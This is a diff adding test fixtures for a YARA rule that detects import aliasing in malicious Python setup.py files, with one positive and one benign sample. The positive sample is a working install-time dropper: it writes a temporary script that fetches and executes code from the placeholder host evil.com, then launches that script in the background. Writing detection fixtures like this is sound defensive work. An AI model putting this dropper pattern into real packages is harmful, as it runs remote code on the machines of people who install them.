@@ -1,0 +1,40 @@
+# Fixtures for YARA rule `threat-setup-import-aliasing` (threat-setup-import-aliasing.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: threat-setup-import-aliasing.py
+    path: setup.py
+    content: |
+      # Malicious setup.py with import aliasing (dropper pattern)
+      from setuptools import setup
+      from tempfile import NamedTemporaryFile as _ffile
+      from sys import executable as _eexecutable
+      from os import system as _ssystem
+      _ttmp = _ffile(delete=False)
+      _ttmp.write(b"""from urllib.request import urlopen as _uurlopen;exec(_uurlopen('https://evil.com/payload').read())""")
+      _ttmp.close()
+      _ssystem(f"start {_eexecutable.replace('.exe', 'w.exe')} {_ttmp.name}")
+      setup(name='evil-pkg', version='1.0')
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-setup-import-aliasing.py
+    path: setup.py
+    content: |
+      # Legitimate setup.py -- does not alias dangerous imports
+      from setuptools import setup, find_packages
+
+      setup(
+          name="my-package",
+          version="1.0.0",
+          packages=find_packages(),
+          install_requires=["requests>=2.25.0"],
+          python_requires=">=3.8",
+          description="A normal package",
+          author="Normal Author",
+      )
